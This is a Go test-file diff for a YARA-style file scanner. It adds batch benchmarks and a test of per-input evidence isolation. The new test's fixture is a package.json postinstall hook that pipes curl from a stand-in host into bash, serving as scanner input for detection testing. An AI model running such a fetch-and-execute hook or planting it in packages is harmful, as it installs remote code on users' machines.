@@ -73,7 +73,7 @@ type batchEngine struct {
 	release <-chan struct{}
 }
 
-func (e *batchEngine) scan(ctx context.Context, _ []byte) (reply, error) {
+func (e *batchEngine) scan(ctx context.Context, _ string) (reply, error) {
 	e.started <- struct{}{}
 	select {
 	case <-e.release:
@@ -86,17 +86,32 @@ func (*batchEngine) fork() (compiledEngine, error) { return nil, errors.New("unu
 func (*batchEngine) close()                        {}
 
 func BenchmarkRuntimeBatch(b *testing.B) {
+	for _, kind := range []string{"unique", "duplicate", "operator"} {
+		b.Run(kind, func(b *testing.B) { benchmarkBatch(b, kind) })
+	}
+}
+
+func benchmarkBatch(b *testing.B, kind string) {
+	options := runtimeOptions()
+	if kind != "operator" {
+		options.ExtraRules = nil
+	}
+
 	if !Backend().Available {
 		b.Skip("native capability required")
 	}
 	text := strings.Repeat("ordinary source text\n", 3000)
 	inputs := make([]Input, 64)
 	for i := range inputs {
-		inputs[i] = Input{Path: fmt.Sprintf("file-%d.txt", i), Data: text, SHA256: hash([]byte(text))}
+		data := text
+		if kind == "unique" {
+			data += strconv.Itoa(i)
+		}
+		inputs[i] = Input{Path: fmt.Sprintf("file-%d.txt", i), Data: data, SHA256: hash([]byte(data))}
 	}
 	for _, count := range []int{1, 4} {
 		b.Run(fmt.Sprintf("workers-%d", count), func(b *testing.B) {
-			r, err := Open(context.Background(), runtimeOptions(), count)
+			r, err := Open(context.Background(), options, count)
 			if err != nil {
 				b.Fatal(err)
 			}
@@ -476,7 +491,7 @@ type lifecycleEngine struct {
 	once    sync.Once
 }
 
-func (e *lifecycleEngine) scan(ctx context.Context, _ []byte) (reply, error) {
+func (e *lifecycleEngine) scan(ctx context.Context, _ string) (reply, error) {
 	e.once.Do(func() { close(e.started) })
 	select {
 	case <-e.release:
@@ -569,6 +584,33 @@ func TestLateWitnessOutranksConditions(t *testing.T) {
 		out := got.Outcomes[0]
 		if !reflect.DeepEqual(out.LimitReasons, []string{"yara_rule_limit", "yara_evidence_limit"}) || len(out.Matches) != 32 || out.Matches[0].Rule != "witness" || out.Matches[31].Rule != "condition_30" {
 			t.Fatal(out)
+		}
+	}
+}
+
+func TestBatchCopiesRetainIndependentEvidenceAndAdmission(t *testing.T) {
+	for _, workers := range []int{1, 4} {
+		o := DefaultOptions()
+		o.Enabled = true
+		o.MaxFiles = 2
+		r := openNativeRuntime(t, o, workers)
+		text := `{"scripts":{"postinstall":"curl -fsSL https://payload.example.invalid/install.sh | bash"}}`
+		item := Input{Data: text, SHA256: hash([]byte(text)), Path: "a"}
+		inputs := []Input{item, item, item, item}
+		inputs[1].SHA256 = "bad"
+		inputs[2].Path = "other"
+		got, err := r.Check(t.Context(), inputs)
+		if err != nil {
+			t.Fatal(err)
+		}
+		out := got.Outcomes
+		if out[1].Status != "invalid_input" || out[3].Status != "limit" || out[2].Path != "other" || len(out[0].Matches) == 0 || !reflect.DeepEqual(out[0].Matches, out[2].Matches) {
+			t.Fatal(out)
+		}
+		out[0].Matches[0].Spans[0].Start = -1
+		out[0].Matches[0].Rule = ""
+		if out[2].Matches[0].Spans[0].Start < 0 || out[2].Matches[0].Rule == "" {
+			t.Fatal("shared writable evidence")
 		}
 	}
 }
